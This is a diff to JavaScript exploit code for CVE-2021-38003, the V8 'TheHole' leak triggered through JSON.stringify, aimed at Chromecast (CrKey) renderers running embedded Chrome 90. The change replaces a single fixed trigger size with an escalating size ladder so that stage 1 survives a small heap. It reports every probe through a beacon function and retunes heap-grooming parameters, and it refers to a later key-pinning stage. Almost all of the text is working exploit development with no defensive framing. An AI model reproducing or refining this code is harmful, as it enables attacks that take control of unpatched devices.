@@ -271,15 +271,17 @@
     };
 
     // ---- Beacon config ----------------------------------------------------
-    // Sized for constrained CrKey renderers (Chrome 90 embedded, small heap):
-    // the original 8 MB string + 10× nesting produced a ~880 MB stringify that
-    // OOM'd the renderer before stage1 could report. Lighter values keep the
-    // CVE-2021-38003 hole trigger intact without exhausting the heap.
+    // Constrained CrKey renderers (Chrome 90 embedded) have a tight heap, so
+    // stage1 now walks an escalating size ladder (see SIZE_LADDER) instead of
+    // one fixed value: each size reports before the next runs, so the last
+    // report that lands marks the ceiling. NEST is the fixed nesting used by
+    // that ladder; STR_LEN below is only a fallback/default, not the trigger
+    // size (the ladder overrides it per step).
     var CFG = {
-      STR_LEN: 0x300000,
-      NEST: 9,
+      STR_LEN: 0x280000,
+      NEST: 8,
       SPARSE_IDX: 20000,
-      GROOM: 0x2800,
+      GROOM: 0x2400,
       GROOM_RETRIES: 3,
       EXT_LEN: 0x8000,
       SCAN_WORDS: 0x1000,
@@ -352,13 +354,29 @@
       return true;
     }
 
-    // stage 1: TheHole leak
-    function trigger() {
+    // stage 1: TheHole leak — ESCALATING LADDER
+    // On constrained CrKey renderers the heap is tight, so we walk sizes in
+    // ascending order. Each size reports its result BEFORE the next one runs,
+    // so the last report that lands marks the ceiling (the largest size the
+    // renderer survives). If any size triggers the hole, we stop and use it.
+    // NEST stays fixed at CFG.NEST; only STR_LEN varies, so we measure one
+    // variable. Output size = NEST*(NEST+1)*STR_LEN.
+    var SIZE_LADDER = [
+      0x100000, // 1 MB   -> ~72 MB output
+      0x180000, // 1.5 MB -> ~108 MB
+      0x200000, // 2 MB   -> ~144 MB (known survivor)
+      0x280000, // 2.5 MB -> ~180 MB
+      0x300000, // 3 MB   -> ~216 MB
+      0x380000, // 3.5 MB -> ~252 MB
+      0x400000  // 4 MB   -> ~288 MB (known killer)
+    ];
+
+    function triggerAt(strLen, nest) {
       let a = [], b = [];
-      let s = '"'.repeat(CFG.STR_LEN);
+      let s = '"'.repeat(strLen);
       a[CFG.SPARSE_IDX] = s;
-      for (let i = 0; i < CFG.NEST; i++) a[i] = s;
-      for (let i = 0; i < CFG.NEST; i++) b[i] = a;
+      for (let i = 0; i < nest; i++) a[i] = s;
+      for (let i = 0; i < nest; i++) b[i] = a;
       var staged = [Object];
       try {
         JSON.stringify(b);
@@ -366,16 +384,31 @@
         var x = hole;
         staged[0] = x;
       }
-      if (staged[0] === Object) throw new Error('could not trigger');
-      return staged;
+      return { triggered: (staged[0] !== Object), hole: staged[0] };
     }
 
     function beaconStage1() {
-      var h0le = trigger();
-      var hole = h0le[0];
-      var diag = 'typeof=' + (typeof hole) + ' !==undef=' + (hole !== undefined) + ' selfeq=' + (hole === hole);
-      beaconReport('stage1', true, 'hole obtained (' + diag + ')');
-      return hole;
+      var NEST = CFG.NEST;
+      for (var i = 0; i < SIZE_LADDER.length; i++) {
+        var size = SIZE_LADDER[i];
+        var mb = (size / 0x100000).toFixed(1);
+        var r = triggerAt(size, NEST);
+        if (r.triggered) {
+          var hole = r.hole;
+          var diag = 'typeof=' + (typeof hole) +
+            ' !==undef=' + (hole !== undefined) +
+            ' selfeq=' + (hole === hole);
+          beaconReport('stage1', true,
+            'TRIGGERED at ' + mb + 'MB/NEST' + NEST + ' (' + diag + ')');
+          return hole;
+        }
+        // No OOM at this size — report and climb. keepalive guarantees this
+        // lands even if the NEXT size kills the renderer.
+        beaconReport('stage1:probe', false,
+          'no trigger @' + mb + 'MB/NEST' + NEST + ' (renderer alive)');
+      }
+      throw new Error('could not trigger at any size up to ' +
+        (SIZE_LADDER[SIZE_LADDER.length - 1] / 0x100000).toFixed(1) + 'MB');
     }
 
     // stage K: pinned keys
